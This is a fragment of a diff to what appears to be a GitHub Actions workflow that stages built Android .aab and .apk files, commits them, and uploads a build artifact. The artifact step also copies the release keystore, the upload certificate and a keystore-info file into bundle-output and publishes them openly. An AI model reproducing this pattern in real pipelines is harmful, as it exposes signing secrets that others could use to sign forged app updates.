+            cp app/build/outputs/bundle/release/*.aab dist/app-release.aab
+          fi
+          if ls app/build/outputs/apk/release/*.apk >/dev/null 2>&1; then
+            cp app/build/outputs/apk/release/*.apk bundle-output/app-release.apk
+            cp app/build/outputs/apk/release/*.apk dist/app-release.apk
+          fi
+          cp release-key.jks bundle-output/release-key.jks
+          cp upload_certificate.pem bundle-output/upload_certificate.pem
+          cp keystore-info.txt bundle-output/keystore-info.txt
+          git config user.name "PlayBundle Studio Bot"
+          git config user.email "bot@playbundlestudio.local"
+          git add dist/ || true
+          if ! git diff --cached --quiet; then
+            git commit -m "Stage latest compiled release artifacts (.aab / .apk) in dist/" || true
+            git pull --rebase || true
+            git push || true
+          fi
+          ls -lh bundle-output/
+
+      - name: Upload Signed Bundle (.aab), APK (.apk) & Keystore (.jks) Artifact
+        uses: actions/upload-artifact@v4
+        with:
+          name: app-bundle-and-keystore
+          path: bundle-output/*
